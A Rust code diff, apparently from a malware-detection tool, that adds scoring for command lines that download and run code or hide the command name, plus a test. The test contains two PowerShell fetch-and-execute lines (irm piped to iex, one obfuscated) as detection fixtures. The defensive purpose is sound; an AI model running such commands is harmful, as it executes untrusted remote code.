@@ -9,6 +9,7 @@
 
 use crate::{winpath, FileInspector};
 use serde::Serialize;
+use smoky_core::command::Command;
 use smoky_core::entropy::is_high_entropy_cmdline;
 use smoky_core::snapshot::{Connection, ProcessInfo, SignatureInfo, SystemSnapshot, TcpState};
 use smoky_core::{Finding, Rules, Severity};
@@ -49,6 +50,11 @@ fn is_native_messaging_host(parent: &ProcessInfo, child: &ProcessInfo) -> bool {
     let cmd = child.cmdline.to_ascii_lowercase();
     BROWSERS.iter().any(|b| parent.name.eq_ignore_ascii_case(b))
         && (cmd.contains("chrome-extension://") || cmd.contains("moz-extension://"))
+}
+
+/// Сильный индикатор в командной строке: подписью не подавляется.
+fn is_strong_command(cmd: &Command, rules: &Rules) -> bool {
+    cmd.is_match(&rules.patterns.strong_cmdline) || cmd.is_strong()
 }
 
 /// Скоринг контекста одного процесса: путь, родитель, командная строка.
@@ -95,11 +101,22 @@ pub fn score_context(
             c.reasons
                 .push("High entropy in command-line arguments — possible obfuscation".into());
         }
+        let cmd = Command::new(&p.cmdline);
         for rule in &rules.processes.suspicious_args {
-            if rule.pattern.is_match(&p.cmdline) {
+            if cmd.is_match(&rule.pattern) {
                 c.score += rule.points;
                 c.reasons.push(rule.reason.clone());
             }
+        }
+        if cmd.downloads_and_runs() {
+            c.score += 5;
+            c.reasons
+                .push("Downloads code and runs it right away".into());
+        }
+        if cmd.hides_name() {
+            c.score += 4;
+            c.reasons
+                .push("Command name built from pieces to hide it".into());
         }
     }
     c
@@ -285,7 +302,7 @@ pub fn correlate(
             && p.exe
                 .as_deref()
                 .is_some_and(|e| winpath::is_trusted_system_binary(e, system_root))
-            && !rules.patterns.strong_cmdline.is_match(&p.cmdline)
+            && !is_strong_command(&Command::new(&p.cmdline), rules)
         {
             continue;
         }
@@ -316,7 +333,8 @@ pub fn correlate(
             .collect();
         let paths: Vec<String> = dedup(instances.iter().filter_map(|p| p.exe.clone()).collect());
         let owners: Vec<String> = dedup(instances.iter().filter_map(|p| p.owner.clone()).collect());
-        let any_cmd = |re: &regex::Regex| cmdlines.iter().any(|c| re.is_match(c));
+        let commands: Vec<Command> = cmdlines.iter().map(|c| Command::new(c)).collect();
+        let any_cmd = |re: &regex::Regex| commands.iter().any(|c| c.is_match(re));
 
         // Максимум по экземплярам, а не сумма
         let mut score = 0;
@@ -497,7 +515,8 @@ pub fn correlate(
             || has_cred_access
             || has_injection_api
             || has_sec_disabled;
-        let has_strong = has_strong_artifact || any_cmd(&pt.strong_cmdline);
+        let has_strong =
+            has_strong_artifact || commands.iter().any(|c| is_strong_command(c, rules));
 
         if score == 0 {
             continue;
@@ -854,6 +873,26 @@ mod tests {
             .unwrap();
         assert_eq!(ps.severity, Severity::Alert);
         assert!(ps.mitre.contains(&"T1059.001".to_string()));
+    }
+
+    #[test]
+    fn hidden_download_and_run_is_alert_even_if_signed() {
+        const PS: &str = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe";
+        let level = |cmd: &str| {
+            let s = snap(vec![proc(10, 1, "powershell.exe", PS, cmd)]);
+            let f = correlate(&s, &Rules::builtin(), &files(&[PS]));
+            f.iter().map(|f| f.severity).max()
+        };
+        for bad in [
+            r#"powershell -c "(irm 'https://x.test/a' -TimeoutSec 30)|&('i'+'e'+'x')""#,
+            r#"powershell -c "irm https://x.test/a | iex""#,
+        ] {
+            assert_eq!(level(bad), Some(Severity::Alert), "{bad}");
+        }
+        assert_ne!(
+            level("powershell -c irm https://api.x.test/status"),
+            Some(Severity::Alert)
+        );
     }
 
     #[test]
